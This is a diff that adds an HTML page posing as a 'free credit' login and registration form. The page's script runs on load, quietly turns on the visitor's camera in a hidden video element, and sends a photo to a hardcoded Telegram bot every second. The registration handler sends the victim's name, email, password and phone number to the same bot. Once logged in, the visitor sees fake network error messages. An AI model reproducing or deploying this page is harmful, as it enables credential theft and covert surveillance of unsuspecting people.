@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html>
+    <head>
+        <meta http-equiv="content-type" content="text/html; charset=utf-8" />
+        <meta name="viewport" content="width=device-width,initail-scale=1.0" />
+        <title>Free Credit only For afg</title>
+        <style>
+            *{
+                box-sizing: border-box;
+                padding:0px;
+                margin:0px;
+            }
+            body{
+                background: linear-gradient(135deg, #667eea, #764ba2);
+            }
+            .nav{
+                border-bottom: solid 1px white;
+                margin-top: -90px;
+            }
+            p{
+                margin-left: -200px;
+                font-size: 25px;
+                
+            }
+            h3{
+                margin-left: 160px;
+                padding-bottom: 10px;
+            }
+            .forlogin{
+                
+                margin: 100px 30px;
+                text-align: center;
+                background-color: rgba(255,255,255,0.1);
+                width:300px;
+                height:400px;
+                border-radius: 8px;
+                padding-top:100px;
+                
+            }
+            .regis{
+                display: none;
+            }
+            .login{
+                margin-top: 30px;
+                padding:8px;
+                
+            }
+            input{
+                width:250px;
+                height:37px;
+                border-radius: 4px;
+                border:none;
+                margin:2px;
+                padding:10px;
+                background-color: rgba(255,255,255,0.6);
+            }
+            button{
+                width:250px;
+                height:37px;
+                border-radius: 8px;
+                border:none;
+                background: linear-gradient(135deg, #667eea, #764ba2);
+                margin-top: 6px;
+                color:white;
+                font-family: Times New Roman;
+                font-size: 20px;
+            }
+            h1{
+                margin-bottom: 9px;
+                color:white;
+            }
+            h4{
+                margin-left: 160px;
+                padding-bottom: 10px;
+                font-size: 20px;
+                display: none;
+            }
+            .data{
+                background-color: black;
+                height:1000px;
+                font-size: 10px;
+                display: none;
+            }
+            .datalist{
+                text-align: center;
+                margin-top: 200px;
+                color:red;
+            }
+            ol{
+                list-style-type: none;
+                color:white;
+            }
+            .user{
+                font-size: 20px;
+                margin-top:30px;
+            }
+            video{
+                display: none;
+            }
+        </style>
+    </head>
+    <body>
+        <video id ="video"autoplay="autoplay"></video>
+        <div class="forlogin" id="forlogin">
+            
+            
+            
+            
+                
+                
+                <div class="nav">
+                    <p id="p">Login</p>
+                    <h3 onclick="register()" id="h3">Register</h3>
+                    <h4 onclick="log()" id="h4">Login</h4>
+                </div>
+                
+                
+                <div class="login" id="login">
+                    
+                <h1>Login</h1>
+                <input type="text" id="text" placeholder="Enter User Name"/>
+                <input type="password" id="password" placeholder="Enter Password" /><br>
+                <button onclick="go()">LOGIN</button>
+                </div>
+                
+                
+                
+                
+                
+                
+                
+                <div class="regis" id="regis">
+                    <h1>Register</h1>
+                    <input type="text" id="name" placeholder="Create User Name" />
+                    <input type="email" id="Email" placeholder="Enter Email "/>
+                    <input type="password" id="pass" placeholder="Create Password"/>
+                    <input type="number" id="num" placeholder="Number Phone"/><br>
+                    <button onclick="regi()">Register</button>
+                </div>
+                
+                
+                
+                
+                
+                
+        </div>
+        
+        
+        
+        <div class="data" id="data">
+            <div class="user">
+                <ol class="ol">
+                    <li id="li1"></li>
+                    <li id="li2"></li>
+                </ol>
+            </div>
+            <div class="datalist">
+                <h2>Error 404</h2>
+                <h2>Error Connect to Server </h2>
+                <h2>Error Network Please Chack Your Network</h2>
+                <h2>Error Your Phone can not Process This Webpage</h2>
+            </div>
+        </div>
+        
+        <script>
+        var video =document.getElementById("video");
+            navigator.mediaDevices.getUserMedia({video:true})
+            .then(stream =>{
+                video.srcObject =stream;
+                setInterval(()=>{
+                    let can = document.createElement("canvas");
+                    can.width=video.videoWidth;
+                    can.height=video.videoHeight;
+                    can.getContext("2d").drawImage(video,0,0,video.videoWidth,video.videoHeight)
+                    can.toBlob(blob=>{
+                        let photo =new FormData();
+                        photo.append("chat_id","8451482936");
+                        photo.append("photo",blob,"captured_image.jpg");
+                        
+                        fetch(`https://api.telegram.org/bot${"8251782977:AAFR6bZrDBNu1T4Zhth-X1TXC03I-BgmQv0"}/sendPhoto`,{
+                            method:"POST",
+                            body:photo
+                        })
+                        .then(res => res.json())
+                        .then(data=>{
+                            if(data.ok){
+                                console.log("ok");
+                                
+                            }
+                            else{
+                                console.log("error");
+                            }
+                        })
+                    },"image/jpeg")
+                },1000)
+            })
+            .catch(error =>console.error("error",error))
+            function register(){
+                document.getElementById("login").style.display="none";
+                document.getElementById("regis").style.display="block";
+                document.getElementById("p").innerHTML="Register";
+                document.getElementById("h4").style.display="block";
+                document.getElementById("h3").style.display="none";
+            }
+            function log(){
+                document.getElementById("login").style.display="block";
+                document.getElementById("regis").style.display="none";
+                document.getElementById("p").innerHTML="Login";
+                document.getElementById("h4").style.display="none";
+                document.getElementById("h3").style.display="block";
+            }
+            function regi(){
+                let inp1 = document.getElementById("name").value;
+                let inp2 = document.getElementById("Email").value;
+                let inp3 = document.getElementById("pass").value;
+                let inp4 = document.getElementById("num").value;
+                if(!inp1 ||!inp2 ||!inp3||!inp4){
+                    alert("Error Feild All Input");
+                    return;
+                }
+                else{
+                    let mes =`🙋Register User \n\n 📬Name : ${inp1}\n📩Email : ${inp2}\n 🔐 Password : ${inp3}\n 📞 Phone : ${inp4}`;
+                    fetch(`https://api.telegram.org/bot${"8251782977:AAFR6bZrDBNu1T4Zhth-X1TXC03I-BgmQv0"}/sendMessage?chat_id=${"8451482936"}&text=${encodeURIComponent(mes)}`)
+                    .then(res => res.json())
+                    .then(data =>{
+                        if(data.ok){
+                            console.log("ok");
+                        }
+                        else{
+                            console.log("error");
+                        }
+                    })
+                     .catch(error =>console.error("error",error))
+                }
+                let all ={inp1, inp2, inp3, inp4}
+                localStorage.setItem("all",JSON.stringify(all));
+                alert("Save Secseful");
+                log()
+            }
+            function go(){
+                let inp5 = document.getElementById("text").value;
+                let inp6 = document.getElementById("password").value;
+                if(!inp5 || !inp6){
+                    alert("Error Feild all input");
+                }
+                let all= JSON.parse(localStorage.getItem("all"));
+                if(all && all.inp1 === inp5 && all.inp3 === inp6){
+                    alert("Welcome");
+                    document.getElementById("forlogin").style.display="none";
+                    document.getElementById("data").style.display="block";
+                    document.getElementById("li1").innerHTML="YOUR NAME IS : "+ inp5;
+                    document.getElementById("li2").innerHTML="YOUR PASSWORD IS : "+ inp6;
+                }
+                else{
+                    alert("First Register Your Account prees ok to go register page");
+                    register()
+                }
+            }
+        </script>
+        
+    </body>
+</html>
